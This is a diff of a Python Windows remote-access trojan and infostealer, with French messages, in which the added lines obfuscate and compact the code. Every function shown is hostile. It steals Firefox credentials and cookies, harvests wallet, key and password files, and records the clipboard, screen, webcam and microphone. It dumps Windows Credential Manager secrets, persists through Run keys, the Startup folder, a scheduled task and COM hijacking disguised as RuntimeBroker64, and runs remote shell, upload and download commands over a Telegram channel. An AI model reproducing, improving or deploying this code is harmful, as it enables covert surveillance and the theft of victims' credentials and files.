+                    res.append(f"[FF] {l.get('hostname','?')}\n  u:{l.get('encryptedUsername','?')}\n  p:{l.get('encryptedPassword','?')}")
+            except Exception:pass
+        ck=pr/"cookies.sqlite"
+        if ck.exists():
+            tmp=_tc(ck)
+            try:
+                c=sqlite3.connect(str(tmp),timeout=3)
+                for h,nm,v,p,ex,sc in c.cursor().execute(
+                    "SELECT host,name,value,path,expiry,isSecure FROM moz_cookies LIMIT 5000").fetchall():
+                    res.append(f"{h}\t{'TRUE' if sc else 'FALSE'}\t{p}\tTRUE\t{ex}\t{nm}\t{v}")
+                c.close()
+            except Exception:pass
+            finally:_tclean(tmp)
+    _stxt(res,"FIREFOX") if res else _st("FIREFOX","vide")
+
+def _sfi():
     import tempfile
-    temp_path = Path(os.getenv("TEMP", tempfile.gettempdir()))
+    tp=Path(os.getenv("TEMP",tempfile.gettempdir()))
     try:
-        free_bytes = shutil.disk_usage(temp_path).free
-        if free_bytes < 50 * 1024 * 1024:
-            send_tagged("FILES", "TEMP insuffisant (<50MB libre)"); return
-    except Exception:
-        pass
-    home = Path.home()
-    scan_roots = [
-        home/"Desktop", home/"Documents", home/"Downloads",
-        home/"OneDrive", home/"OneDrive - Personal",
-        Path(os.getenv("USERPROFILE", str(home))),
-        Path(os.getenv("APPDATA", ""))/"Microsoft/Credentials",
-        Path(os.getenv("APPDATA", ""))/"Microsoft/Protect",
-    ]
-    extensions = {
-        ".txt",".pdf",".doc",".docx",".xls",".xlsx",
-        ".key",".pem",".ppk",".ovpn",".wallet",".dat",
-        ".kdbx",".psafe3",".json",".csv",".xml",".env",
-        ".cfg",".ini",".conf",".rdp",".p12",".pfx",
-        ".sql",".db",".sqlite",".log",".asc",".gpg",
-    }
-    keywords = {
-        "seed","wallet","recovery","mnemonic","private",
-        "password","passwd","secret","backup","2fa",
-        "credential","api_key","apikey","token","auth",
-        "login","account","access_key","aws","azure",
-        "ssh","id_rsa","id_ed25519","keepass","bitwarden",
-        "ledger","trezor","metamask","phrase","keystore",
-    }
-    targets = []
-    for root in scan_roots:
-        if not root.exists(): continue
+        if shutil.disk_usage(tp).free<50*1024*1024:_st("FILES","TEMP insuffisant");return
+    except Exception:pass
+    hm=Path.home()
+    SR=[hm/"Desktop",hm/"Documents",hm/"Downloads",hm/"OneDrive",
+        Path(os.getenv("USERPROFILE",str(hm))),
+        Path(os.getenv("APPDATA",""))/"Microsoft/Credentials"]
+    EX={".txt",".pdf",".doc",".docx",".xls",".xlsx",".key",".pem",".ppk",
+        ".ovpn",".wallet",".dat",".kdbx",".json",".csv",".env",".cfg",
+        ".ini",".conf",".rdp",".p12",".pfx",".sql",".db",".sqlite",".gpg"}
+    KW={"seed","wallet","recovery","mnemonic","private","password","passwd",
+        "secret","backup","credential","api_key","token","auth","login",
+        "ssh","id_rsa","keepass","bitwarden","ledger","trezor","metamask"}
+    tg=[]
+    for rt in SR:
+        if not rt.exists():continue
         try:
-            for fi in root.rglob("*"):
+            for fi in rt.rglob("*"):
                 try:
-                    if not fi.is_file(): continue
-                    sz = fi.stat().st_size
-                    if sz > 20*1024*1024 or sz == 0: continue
-                    if fi.suffix.lower() in extensions or any(kw in fi.name.lower() for kw in keywords):
-                        targets.append(fi)
-                except Exception:
-                    continue
-        except Exception:
-            continue
-    if not targets:
-        send_tagged("FILES", "rien trouvé"); return
-    batches = [targets[i:i+100] for i in range(0, min(len(targets), 500), 100)]
-    for idx, batch in enumerate(batches):
-        zp = temp_path / f"files_{idx}.zip"
+                    if not fi.is_file():continue
+                    sz=fi.stat().st_size
+                    if sz>20*1024*1024 or sz==0:continue
+                    if fi.suffix.lower() in EX or any(k in fi.name.lower() for k in KW):tg.append(fi)
+                except Exception:continue
+        except Exception:continue
+    if not tg:_st("FILES","rien");return
+    bt=[tg[i:i+100] for i in range(0,min(len(tg),500),100)]
+    for idx,batch in enumerate(bt):
+        zp=tp/f"f_{idx}.zip"
         try:
-            with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
+            with zipfile.ZipFile(zp,"w",zipfile.ZIP_DEFLATED) as z:
                 for fi in batch:
-                    try: z.write(fi, f"{fi.parent.name}/{fi.name}")
-                    except Exception: pass
-            _send_file_chunked(zp, caption=f"📁 Files batch {idx+1}/{len(batches)}")
-        except Exception as e:
-            send_tagged("FILES ERR", f"batch {idx}: `{e}`")
-        finally:
-            zp.unlink(missing_ok=True)
-    send_tagged("FILES", f"{len(targets)} trouvés, {min(len(targets),500)} envoyés")
+                    try:z.write(fi,f"{fi.parent.name}/{fi.name}")
+                    except Exception:pass
+            _sfc(zp,cap=f"📁 batch {idx+1}/{len(bt)}")
+        except Exception as e:_st("FILES ERR",f"`{e}`")
+        finally:zp.unlink(missing_ok=True)
+    _st("FILES",f"{len(tg)} fichiers")
 
-def steal_clipboard():
+def _scb():
     try:
-        u32 = ctypes.windll.user32; k32_ = ctypes.windll.kernel32
-        u32.OpenClipboard(0)
-        h = u32.GetClipboardData(13)
+        u32=ctypes.windll.user32;k32_=ctypes.windll.kernel32
+        u32.OpenClipboard(0);h=u32.GetClipboardData(13)
         if h:
-            ptr = k32_.GlobalLock(h)
+            ptr=k32_.GlobalLock(h)
             if ptr:
-                text = ctypes.wstring_at(ptr)
-                k32_.GlobalUnlock(h)
-                if text.strip():
-                    send_tagged("CLIPBOARD", f"```\n{text[:3000]}\n```")
+                tx=ctypes.wstring_at(ptr);k32_.GlobalUnlock(h)
+                if tx.strip():_st("CLIPBOARD",f"```\n{tx[:3000]}\n```")
         u32.CloseClipboard()
-    except Exception:
-        pass
+    except Exception:pass
     try:
-        img = _import("PIL.Image").grabclipboard()
+        img=_im("PIL.Image").grabclipboard()
         if img:
-            import tempfile as tf
-            out = Path(tf.mktemp(suffix=".png"))
-            img.save(out)
-            send_photo(out, caption="📋 Clipboard image")
-            out.unlink(missing_ok=True)
-    except Exception:
-        pass
+            import tempfile as tf;out=Path(tf.mktemp(suffix=".png"));img.save(out)
+            _sp(out,cap="📋 Clip img");out.unlink(missing_ok=True)
+    except Exception:pass
 
-def screenshot():
+def _ss():
     import tempfile
-    mss = _import("mss")
+    mss=_im("mss")
     with mss.mss() as s:
-        for i, mon in enumerate(s.monitors[1:], 1):
-            out = Path(tempfile.mktemp(suffix=".png"))
-            img = s.grab(mon)
-            mss.tools.to_png(img.rgb, img.size, output=str(out))
-            send_photo(out, caption=f"🖥 Screenshot monitor {i}")
-            out.unlink(missing_ok=True)
+        for i,m in enumerate(s.monitors[1:],1):
+            out=Path(tempfile.mktemp(suffix=".png"));img=s.grab(m)
+            mss.tools.to_png(img.rgb,img.size,output=str(out))
+            _sp(out,cap=f"🖥 mon {i}");out.unlink(missing_ok=True)
 
-def webcam_snap():
+def _swc():
     import tempfile
-    cv2 = _import("cv2")
+    cv2=_im("cv2")
     for idx in range(3):
-        cap = cv2.VideoCapture(idx)
-        if not cap.isOpened(): continue
-        for _ in range(5): cap.read()
-        ret, frame = cap.read()
-        cap.release()
+        cap=cv2.VideoCapture(idx)
+        if not cap.isOpened():continue
+        for _ in range(5):cap.read()
+        ret,fr=cap.read();cap.release()
         if ret:
-            out = Path(tempfile.mktemp(suffix=".jpg"))
-            cv2.imwrite(str(out), frame)
-            send_photo(out, caption=f"📷 Webcam idx={idx}")
-            out.unlink(missing_ok=True)
-            return
-    send_tagged("WEBCAM", "aucun device")
+            out=Path(tempfile.mktemp(suffix=".jpg"));cv2.imwrite(str(out),fr)
+            _sp(out,cap=f"📷 cam {idx}");out.unlink(missing_ok=True);return
+    _st("WEBCAM","aucun")
 
-def persist():
+def _per():
     import winreg
-    exe = sys.executable; methods = []
-    for hive, sub, val in [
-        (winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run",     "RuntimeBroker64"),
-        (winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\RunOnce", "RuntimeBroker64"),
-    ]:
+    exe=sys.executable;mt=[]
+    for hv,sub,val in[
+        (winreg.HKEY_CURRENT_USER,_s(34),_s(70)),
+        (winreg.HKEY_CURRENT_USER,_s(35),_s(70))]:
         try:
-            k = winreg.OpenKey(hive, sub, 0, winreg.KEY_READ | winreg.KEY_SET_VALUE)
+            k=winreg.OpenKey(hv,sub,0,winreg.KEY_READ|winreg.KEY_SET_VALUE)
             try:
-                existing, _ = winreg.QueryValueEx(k, val)
-                if existing == exe:
-                    methods.append(f"{sub.split(chr(92))[-1]}(déjà)")
-                    winreg.CloseKey(k); continue
-            except FileNotFoundError:
-                pass
-            winreg.SetValueEx(k, val, 0, winreg.REG_SZ, exe)
-            winreg.CloseKey(k)
-            methods.append(sub.split("\\")[-1])
-        except Exception:
-            pass
+                ex,_=winreg.QueryValueEx(k,val)
+                if ex==exe:mt.append(f"{sub.split(chr(92))[-1]}(déjà)");winreg.CloseKey(k);continue
+            except FileNotFoundError:pass
+            winreg.SetValueEx(k,val,0,winreg.REG_SZ,exe);winreg.CloseKey(k);mt.append(sub.split("\\")[-1])
+        except Exception:pass
     try:
-        startup = Path(os.getenv("APPDATA","")) / "Microsoft/Windows/Start Menu/Programs/Startup"
-        dst = startup / "RuntimeBroker64.exe"
-        if not dst.exists():
-            shutil.copy2(exe, dst); methods.append("Startup")
-        else:
-            methods.append("Startup(déjà)")
-    except Exception:
-        pass
+        st=Path(os.getenv("APPDATA",""))/_s(55)
+        dst=st/f"{_s(70)}.exe"
+        if not dst.exists():shutil.copy2(exe,dst);mt.append("Startup")
+        else:mt.append("Startup(déjà)")
+    except Exception:pass
     try:
-        subprocess.run(
-            ["schtasks","/create","/tn","RuntimeBroker64Update",
-             "/tr",exe,"/sc","onlogon","/rl","highest","/f"],
-            capture_output=True, timeout=10,
-        )
-        methods.append("Task")
-    except Exception:
-        pass
-    _clsids_hijack = [
-        r"Software\Classes\CLSID\{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}",
-        r"Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}",
-    ]
-    for clsid_sub in _clsids_hijack:
+        subprocess.run(["schtasks","/create","/tn",_s(71),"/tr",exe,"/sc","onlogon","/rl","highest","/f"],
+                       capture_output=True,timeout=10)
+        mt.append("Task")
+    except Exception:pass
+    _CL=[r"Software\Classes\CLSID\{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}",
+         r"Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}"]
+    for cs in _CL:
         try:
-            k = winreg.CreateKey(winreg.HKEY_CURRENT_USER, clsid_sub + r"\InprocServer32")
-            winreg.SetValueEx(k, "", 0, winreg.REG_SZ, exe)
-            winreg.SetValueEx(k, "ThreadingModel", 0, winreg.REG_SZ, "Apartment")
-            winreg.CloseKey(k)
-            methods.append(f"COMhijack({clsid_sub.split(chr(123))[1][:8]})")
-        except Exception:
-            pass
-    send_tagged("PERSIST", f"`{exe}`\nMéthodes: {', '.join(methods) or 'aucune'}")
+            k=winreg.CreateKey(winreg.HKEY_CURRENT_USER,cs+r"\InprocServer32")
+            winreg.SetValueEx(k,"",0,winreg.REG_SZ,exe);winreg.SetValueEx(k,"ThreadingModel",0,winreg.REG_SZ,"Apartment")
+            winreg.CloseKey(k);mt.append(f"COM({cs.split(chr(123))[1][:8]})")
+        except Exception:pass
+    _st("PERSIST",f"`{exe}`\n{', '.join(mt) or'aucune'}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# COMMANDES C2 — SHELL / FILE OPS (v14 — fixes)
-# ══════════════════════════════════════════════════════════════════════════════
-
-def shell(cmd: str):
-    """
-    Exécute cmd via CreateProcess (pas cmd.exe /c) pour éviter
-    les problèmes de quoting et récupère stdout+stderr ensemble.
-    Fallback sur cmd.exe /c si CreateProcess échoue.
-    Timeout 60 s, sortie tronquée à 3800 chars.
-    """
-    output = ""
+# ── C2 COMMANDS ───────────────────────────────────────────────────────────────
+def _sh(cmd):
     try:
-        result = subprocess.run(
-            cmd,
-            shell=True,
-            capture_output=True,
-            timeout=60,
-            text=True,
-            encoding="utf-8",
-            errors="replace",
-        )
-        output = (result.stdout + result.stderr).strip()
-        if not output:
-            output = f"[exit {result.returncode}]"
-    except subprocess.TimeoutExpired:
-        output = "[timeout 60s]"
-    except Exception as e:
-        output = f"[erreur: {e}]"
-    send_tagged("SHELL", f"```\n{output[:3800]}\n```")
+        r=subprocess.run(cmd,shell=True,capture_output=True,timeout=60,text=True,encoding="utf-8",errors="replace")
+        o=(r.stdout+r.stderr).strip() or f"[exit {r.returncode}]"
+    except subprocess.TimeoutExpired:o="[timeout]"
+    except Exception as e:o=f"[err: {e}]"
+    _st("SHELL",f"```\n{o[:3800]}\n```")
 
-
-def dl_file(path: str):
-    """
-    Envoie un fichier local vers Telegram.
-    Accepte un chemin absolu ou relatif à CWD.
-    Si c'est un dossier, zippe d'abord.
-    """
+def _dl(path):
     import tempfile
-    p = Path(path.strip())
+    p=Path(path.strip())
     if not p.exists():
-        # Essai relatif à CWD
-        p2 = Path(os.getcwd()) / path.strip()
-        if p2.exists():
-            p = p2
-        else:
-            send_tagged("DL", f"introuvable: `{path}`")
-            return
+        p2=Path(os.getcwd())/path.strip()
+        if p2.exists():p=p2
+        else:_st("DL",f"introuvable: `{path}`");return
     if p.is_dir():
-        zp = Path(tempfile.mktemp(suffix=".zip"))
+        zp=Path(tempfile.mktemp(suffix=".zip"))
         try:
-            with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED, compresslevel=9) as z:
+            with zipfile.ZipFile(zp,"w",zipfile.ZIP_DEFLATED,compresslevel=9) as z:
                 for fi in p.rglob("*"):
                     if fi.is_file():
-                        try: z.write(fi, fi.relative_to(p.parent))
-                        except Exception: pass
-            _send_file_chunked(zp, caption=f"📥 DL dir: `{path}`")
-        finally:
-            zp.unlink(missing_ok=True)
-    else:
-        _send_file_chunked(p, caption=f"📥 DL: `{p.name}` ({p.stat().st_size:,} B)")
+                        try:z.write(fi,fi.relative_to(p.parent))
+                        except Exception:pass
+            _sfc(zp,cap=f"📥 dir `{path}`")
+        finally:zp.unlink(missing_ok=True)
+    else:_sfc(p,cap=f"📥 `{p.name}` ({p.stat().st_size:,} B)")
 
-
-def ul_file(url: str, dest: str):
-    """
-    Télécharge url et sauvegarde dans dest.
-    Crée les dossiers manquants, vérifie l'espace disque,
-    rapporte taille reçue vs Content-Length.
-    """
-    url  = url.strip()
-    dest = dest.strip()
-    dst  = Path(dest)
+def _ul(url,dest):
+    dst=Path(dest.strip())
+    try:dst.parent.mkdir(parents=True,exist_ok=True)
+    except Exception as e:_st("UL ERR",f"`{e}`");return
     try:
-        dst.parent.mkdir(parents=True, exist_ok=True)
-    except Exception as e:
-        send_tagged("UL ERR", f"mkdir: `{e}`")
-        return
-    try:
-        with _session().get(url, timeout=120, stream=True) as r:
+        with _sess().get(url.strip(),timeout=120,stream=True) as r:
             r.raise_for_status()
-            content_length = int(r.headers.get("Content-Length", 0))
-            received = 0
-            with open(dst, "wb") as f:
-                for chunk in r.iter_content(chunk_size=65536):
-                    if chunk:
-                        f.write(chunk)
-                        received += len(chunk)
-        actual = dst.stat().st_size
-        note = ""
-        if content_length and actual != content_length:
-            note = f" ⚠️ attendu {content_length:,} B"
-        send_tagged("UL", f"✅ `{dest}` — {actual:,} B{note}")
-    except Exception as e:
-        # Nettoyage partiel si le fichier est corrompu
-        try:
-            if dst.exists() and dst.stat().st_size == 0:
-                dst.unlink()
-        except Exception:
-            pass
-        send_tagged("UL ERR", f"`{e}`")
+            with open(dst,"wb") as f:
+                for ck in r.iter_content(chunk_size=65536):
+                    if ck:f.write(ck)
+        _st("UL",f"✅ `{dest}` {dst.stat().st_size:,} B")
+    except Exception as e:_st("UL ERR",f"`{e}`")
 
-
-# ══════════════════════════════════════════════════════════════════════════════
-# COMMANDES C2 (suite)
-# ══════════════════════════════════════════════════════════════════════════════
-
-def cmd_microphone(seconds: int = 10):
+def _mic(sec=10):
     import tempfile
-    try:
-        pyaudio = _import("pyaudio")
-    except Exception:
-        send_tagged("MICROPHONE", "pyaudio manquant"); return
-    RATE = 44100; CHUNK = 1024
-    pa     = pyaudio.PyAudio()
-    stream = pa.open(format=pyaudio.paInt16, channels=1, rate=RATE,
-                     input=True, frames_per_buffer=CHUNK)
-    frames = []
-    for _ in range(int(RATE / CHUNK * seconds)):
-        frames.append(stream.read(CHUNK, exception_on_overflow=False))
-    stream.stop_stream(); stream.close(); pa.terminate()
-    out = Path(tempfile.mktemp(suffix=".wav"))
-    with wave.open(str(out), "wb") as wf:
-        wf.setnchannels(1)
-        wf.setsampwidth(pa.get_sample_size(pyaudio.paInt16))
-        wf.setframerate(RATE)
-        wf.writeframes(b"".join(frames))
-    send_file(out, caption=f"🎤 Microphone {seconds}s")
-    out.unlink(missing_ok=True)
+    try:pa=_im("pyaudio")
+    except Exception:_st("MIC","pyaudio manquant");return
+    PA=pa.PyAudio();st=PA.open(format=pa.paInt16,channels=1,rate=44100,input=True,frames_per_buffer=1024)
+    fr=[]
+    for _ in range(int(44100/1024*sec)):fr.append(st.read(1024,exception_on_overflow=False))
+    st.stop_stream();st.close();PA.terminate()
+    out=Path(tempfile.mktemp(suffix=".wav"))
+    with wave.open(str(out),"wb") as wf:
+        wf.setnchannels(1);wf.setsampwidth(PA.get_sample_size(pa.paInt16));wf.setframerate(44100);wf.writeframes(b"".join(fr))
+    _sf(out,cap=f"🎤 {sec}s");out.unlink(missing_ok=True)
 
-def cmd_passwords():
-    results = []
+def _pw():
+    res=[]
     try:
         import win32cred
-        creds = win32cred.CredEnumerate(None, 0)
-        for c in (creds or []):
-            target = c.get("TargetName", "?")
-            user   = c.get("UserName", "?")
-            blob   = c.get("CredentialBlob", b"")
-            try:
-                pwd = blob.decode("utf-16-le").strip("\x00") if blob else ""
-            except Exception:
-                pwd = blob.hex() if blob else ""
-            results.append(f"[CredMan] {target}\n  u: {user}\n  p: {pwd}")
-    except Exception as e:
-        results.append(f"[CredMan err] {e}")
-    if not results:
-        try:
-            out_ = subprocess.check_output(["cmdkey", "/list"], text=True, stderr=subprocess.DEVNULL)
-            results.append(out_[:3000])
-        except Exception:
-            pass
-    _send_text_tagged(results, "PASSWORDS") if results else send_tagged("PASSWORDS", "vide / accès refusé")
+        cr=win32cred.CredEnumerate(None,0)
+        for c in(cr or[]):
+            bl=c.get("CredentialBlob",b"")
+            try:pw=bl.decode("utf-16-le").strip("\x00") if bl else""
+            except Exception:pw=bl.hex() if bl else""
+            res.append(f"[CM] {c.get('TargetName','?')}\n  u:{c.get('UserName','?')}\n  p:{pw}")
+    except Exception as e:res.append(f"[CM err] {e}")
+    _stxt(res,"PASSWORDS") if res else _st("PASSWORDS","vide")
 
-def cmd_processes():
-    lines = []
+def _ps():
+    L=[]
     try:
-        psutil = _import("psutil")
-        for p in sorted(psutil.process_iter(["pid","name","username","memory_info","cpu_percent"]),
-                        key=lambda x: x.info.get("memory_info").rss if x.info.get("memory_info") else 0,
-                        reverse=True):
+        ps=_im("psutil")
+        for p in sorted(ps.process_iter(["pid","name","username","memory_info"]),
+                        key=lambda x:x.info.get("memory_info").rss if x.info.get("memory_info") else 0,reverse=True):
             try:
-                mem = p.info["memory_info"].rss // 1024 // 1024 if p.info.get("memory_info") else 0
-                lines.append(f"PID {p.info['pid']:6} | {mem:5} MB | {p.info.get('username','?')[:20]:20} | {p.info['name']}")
-            except Exception:
-                continue
+                m=p.info["memory_info"].rss//1024//1024 if p.info.get("memory_info") else 0
+                L.append(f"PID {p.info['pid']:6}|{m:5}MB|{(p.info.get('username') or'?')[:20]:20}|{p.info['name']}")
+            except Exception:continue
     except Exception:
-        try:
-            out_ = subprocess.check_output(["tasklist"], text=True, stderr=subprocess.DEVNULL)
-            lines = out_.splitlines()
-        except Exception:
-            pass
-    _send_text_tagged(lines, "PROCESSES") if lines else send_tagged("PROCESSES", "erreur")
+        try:L=subprocess.check_output(["tasklist"],text=True,stderr=subprocess.DEVNULL).splitlines()
+        except Exception:pass
+    _stxt(L,"PROCESSES") if L else _st("PROCESSES","err")
 
-def cmd_netstat():
-    lines = []
+def _ns():
+    L=[]
     try:
-        psutil = _import("psutil")
-        for conn in psutil.net_connections(kind="inet"):
+        ps=_im("psutil")
+        for c in ps.net_connections(kind="inet"):
             try:
-                laddr = f"{conn.laddr.ip}:{conn.laddr.port}" if conn.laddr else "?"
-                raddr = f"{conn.raddr.ip}:{conn.raddr.port}" if conn.raddr else "*"
-                pid   = conn.pid or 0
-                name  = "?"
-                try: name = psutil.Process(pid).name() if pid else "?"
-                except Exception: pass
-                lines.append(f"{conn.type.name:4} {laddr:25} -> {raddr:25} {conn.status:12} PID={pid} ({name})")
-            except Exception:
-                continue
+                la=f"{c.laddr.ip}:{c.laddr.port}" if c.laddr else"?"
+                ra=f"{c.raddr.ip}:{c.raddr.port}" if c.raddr else"*"
+                nm="?"
+                try:nm=ps.Process(c.pid).name() if c.pid else"?"
+                except Exception:pass
+                L.append(f"{c.type.name:4} {la:25}->{ra:25} {c.status:12} {c.pid}({nm})")
+            except Exception:continue
     except Exception:
-        try:
-            out_ = subprocess.check_output(["netstat", "-ano"], text=True, stderr=subprocess.DEVNULL)
-            lines = out_.splitlines()
-        except Exception:
-            pass
-    _send_text_tagged(lines, "NETSTAT") if lines else send_tagged("NETSTAT", "erreur")
+        try:L=subprocess.check_output(["netstat","-ano"],text=True,stderr=subprocess.DEVNULL).splitlines()
+        except Exception:pass
+    _stxt(L,"NETSTAT") if L else _st("NETSTAT","err")
 
-def cmd_registry():
+def _reg():
     import winreg
-    keys = [
-        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Microsoft\Windows NT\CurrentVersion"),
-        (winreg.HKEY_LOCAL_MACHINE, r"SYSTEM\CurrentControlSet\Services\Tcpip\Parameters"),
-        (winreg.HKEY_CURRENT_USER,  r"Software\Microsoft\Windows\CurrentVersion\Run"),
-        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Run"),
-        (winreg.HKEY_CURRENT_USER,  r"Software\Microsoft\Internet Explorer\IntelliForms\Storage2"),
-        (winreg.HKEY_LOCAL_MACHINE, r"SYSTEM\CurrentControlSet\Control\Terminal Server"),
-        (winreg.HKEY_CURRENT_USER,  r"Software\SimonTatham\PuTTY\Sessions"),
-        (winreg.HKEY_CURRENT_USER,  r"Software\Martin Prikryl\WinSCP 2\Sessions"),
-    ]
-    results = []
-    for hive, sub in keys:
+    KS=[(winreg.HKEY_LOCAL_MACHINE,_s(33)),(winreg.HKEY_CURRENT_USER,_s(34)),
+        (winreg.HKEY_LOCAL_MACHINE,r"SOFTWARE\Microsoft\Windows\CurrentVersion\Run"),
+        (winreg.HKEY_CURRENT_USER,r"Software\SimonTatham\PuTTY\Sessions"),
+        (winreg.HKEY_CURRENT_USER,r"Software\Martin Prikryl\WinSCP 2\Sessions")]
+    res=[]
+    for hv,sub in KS:
         try:
-            k = winreg.OpenKey(hive, sub)
-            i = 0
+            k=winreg.OpenKey(hv,sub);i=0
             while True:
-                try:
-                    name, data, _ = winreg.EnumValue(k, i)
-                    results.append(f"[{sub}]\n  {name} = {str(data)[:200]}")
-                    i += 1
-                except OSError: break
+                try:nm,d,_=winreg.EnumValue(k,i);res.append(f"[{sub}]\n  {nm}={str(d)[:200]}");i+=1
+                except OSError:break
             winreg.CloseKey(k)
-        except Exception:
-            continue
-    _send_text_tagged(results, "REGISTRY") if results else send_tagged("REGISTRY", "vide")
+        except Exception:continue
+    _stxt(res,"REGISTRY") if res else _st("REGISTRY","vide")
 
-def cmd_installed():
+def _ins():
     import winreg
-    results = []
-    for hive, sub in [
-        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall"),
-        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall"),
-        (winreg.HKEY_CURRENT_USER,  r"SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall"),
-    ]:
+    res=[]
+    for hv,sub in[(winreg.HKEY_LOCAL_MACHINE,r"SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall"),
+                  (winreg.HKEY_LOCAL_MACHINE,r"SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall"),
+                  (winreg.HKEY_CURRENT_USER, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall")]:
         try:
-            k = winreg.OpenKey(hive, sub)
-            i = 0
+            k=winreg.OpenKey(hv,sub);i=0
             while True:
                 try:
-                    sub_name = winreg.EnumKey(k, i)
-                    sk = winreg.OpenKey(k, sub_name)
+                    sn=winreg.EnumKey(k,i);sk=winreg.OpenKey(k,sn)
                     try:
-                        name, _, _ = winreg.QueryValueEx(sk, "DisplayName")
-                        try: ver, _, _ = winreg.QueryValueEx(sk, "DisplayVersion")
-                        except: ver = "?"
-                        results.append(f"{name} — v{ver}")
-                    except Exception:
-                        pass
-                    winreg.CloseKey(sk); i += 1
-                except OSError: break
+                        nm,_,_=winreg.QueryValueEx(sk,"DisplayName")
+                        try:v,_,_=winreg.QueryValueEx(sk,"DisplayVersion")
+                        except:v="?"
+                        res.append(f"{nm} v{v}")
+                    except Exception:pass
+                    winreg.CloseKey(sk);i+=1
+                except OSError:break
             winreg.CloseKey(k)
-        except Exception:
-            continue
-    results = sorted(set(results))
-    _send_text_tagged(results, "INSTALLED") if results else send_tagged("INSTALLED", "vide")
+        except Exception:continue
+    _stxt(sorted(set(res)),"INSTALLED") if res else _st("INSTALLED","vide")
 
-def cmd_kill(pid_str: str):
-    try:
-        pid = int(pid_str.strip())
-        subprocess.run(["taskkill", "/PID", str(pid), "/F"], capture_output=True, timeout=5)
-        send_tagged("KILL", f"PID `{pid}` terminé")
-    except Exception as e:
-        send_tagged("KILL", f"erreur: `{e}`")
+def _kl_pid(pid):
+    try:subprocess.run(["taskkill","/PID",str(int(pid.strip())),"/F"],capture_output=True,timeout=5);_st("KILL",f"PID `{pid}` ok")
+    except Exception as e:_st("KILL",f"`{e}`")
 
-def cmd_msgbox(msg: str):
-    threading.Thread(target=lambda: ctypes.windll.user32.MessageBoxW(0, msg, "System", 0x10), daemon=True).start()
-    send_tagged("MSGBOX", f"affiché: `{msg}`")
+def _mb(msg):
+    threading.Thread(target=lambda:ctypes.windll.user32.MessageBoxW(0,msg,"System",0x10),daemon=True).start()
+    _st("MSGBOX",f"affiché: `{msg}`")
 
-def cmd_wallpaper(url_or_path: str):
+def _wp(src):
     import tempfile
-    SPI_SETDESKWALLPAPER = 20
-    path = url_or_path.strip()
-    if path.startswith("http"):
+    if src.startswith("http"):
         try:
-            r   = _session().get(path, timeout=30)
-            tmp = Path(tempfile.mktemp(suffix=".jpg"))
-            tmp.write_bytes(r.content)
-            path = str(tmp)
-        except Exception as e:
-            send_tagged("WALLPAPER", f"dl erreur: `{e}`"); return
-    result = ctypes.windll.user32.SystemParametersInfoW(SPI_SETDESKWALLPAPER, 0, path, 3)
-    send_tagged("WALLPAPER", f"{'OK' if result else 'KO'} — `{path}`")
+            r=_sess().get(src,timeout=30);tmp=Path(tempfile.mktemp(suffix=".jpg"));tmp.write_bytes(r.content);src=str(tmp)
+        except Exception as e:_st("WP",f"err: `{e}`");return
+    ctypes.windll.user32.SystemParametersInfoW(20,0,src,3);_st("WP","OK")
 
-def cmd_cd(path: str):
-    try:
-        os.chdir(path.strip())
-        send_tagged("CD", f"`{os.getcwd()}`")
-    except Exception as e:
-        send_tagged("CD", f"erreur: `{e}`")
+def _cd(p):
+    try:os.chdir(p.strip());_st("CD",f"`{os.getcwd()}`")
+    except Exception as e:_st("CD",f"`{e}`")
 
-def cmd_ls(path: str = "."):
+def _ls(p="."):
     try:
-        p = Path(path.strip()); lines = []
-        for item in sorted(p.iterdir()):
+        L=[]
+        for it in sorted(Path(p.strip()).iterdir()):
             try:
-                stat = item.stat()
-                typ  = "📁" if item.is_dir() else "📄"
-                lines.append(f"{typ} {item.name:40} {stat.st_size:>12} B")
-            except Exception:
-                lines.append(f"? {item.name}")
-        _send_text_tagged(lines, f"LS {p}") if lines else send_tagged("LS", "dossier vide")
-    except Exception as e:
-        send_tagged("LS", f"erreur: `{e}`")
+                s=it.stat();L.append(f"{'📁' if it.is_dir() else '📄'} {it.name:40} {s.st_size:>12} B")
+            except Exception:L.append(f"? {it.name}")
+        _stxt(L,f"LS {p}") if L else _st("LS","vide")
+    except Exception as e:_st("LS",f"`{e}`")
 
-def cmd_zip(path: str):
+def _zp(path):
     import tempfile
-    p = Path(path.strip())
-    if not p.exists():
-        send_tagged("ZIP", f"introuvable: `{path}`"); return
-    zp = Path(tempfile.mktemp(suffix=".zip"))
+    p=Path(path.strip())
+    if not p.exists():_st("ZIP",f"introuvable: `{path}`");return
+    zp=Path(tempfile.mktemp(suffix=".zip"))
     try:
-        with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED, compresslevel=9) as z:
+        with zipfile.ZipFile(zp,"w",zipfile.ZIP_DEFLATED,compresslevel=9) as z:
             if p.is_dir():
                 for fi in p.rglob("*"):
                     if fi.is_file():
-                        try: z.write(fi, fi.relative_to(p.parent))
-                        except Exception: pass
-            else:
-                z.write(p, p.name)
-        _send_file_chunked(zp, caption=f"🗜 ZIP: `{path}`")
-    except Exception as e:
-        send_tagged("ZIP", f"erreur: `{e}`")
-    finally:
-        zp.unlink(missing_ok=True)
+                        try:z.write(fi,fi.relative_to(p.parent))
+                        except Exception:pass
+            else:z.write(p,p.name)
+        _sfc(zp,cap=f"🗜 `{path}`")
+    except Exception as e:_st("ZIP",f"`{e}`")
+    finally:zp.unlink(missing_ok=True)
 
